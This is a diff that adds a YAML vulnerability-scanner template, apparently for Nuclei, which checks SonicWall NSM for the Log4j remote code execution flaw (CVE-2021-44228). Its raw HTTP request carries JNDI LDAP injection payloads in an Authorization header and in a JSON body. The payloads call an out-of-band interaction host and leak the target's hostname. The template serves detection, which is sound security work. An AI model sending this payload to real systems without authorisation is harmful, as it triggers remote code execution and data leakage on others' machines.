@@ -1,0 +1,55 @@
+id: sonicwall-nsm-log4j-rce
+info:
+  name: Sonicwall NSM - Remote Code Execution (Apache Log4j)
+  severity: critical
+  tags:
+  - cve
+  - cve2021
+  - rce
+  - jndi
+  - log4j
+  - sonicwall
+  - oast
+  - kev
+  - vuln
+  cve: CVE-2021-44228
+requests:
+- raw:
+  - 'POST /api/sonicos/auth HTTP/1.1
+
+    Host: {{Hostname}}
+
+    X-Snwl-Timer: no-reset
+
+    Authorization: Digest username="${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.username.{{interactsh-url}}/}",
+    realm="admin-users@x.x.x.x", uri="/api/sonicos/auth", algorithm=SHA-256
+
+    Content-Type: application/json
+
+    Accept: application/json, text/plain, /
+
+    X-Snwl-Api-Scope: extended
+
+    Origin: {{RootURL}}
+
+    Referer: {{RootURL}}
+
+
+    {"override":false,"snwl":"${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.username.{{interactsh-url}}/{{str}}}"}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - dns
+  - type: regex
+    part: all
+    condition: or
+    regex:
+    - \d{6}\.([a-zA-Z0-9\.\-]+)\.([a-z0-9]+)\.([a-z0-9]+)\.([a-z0-9]+)\.\w+
+fingerprint:
+  technologies:
+  - sonicwall
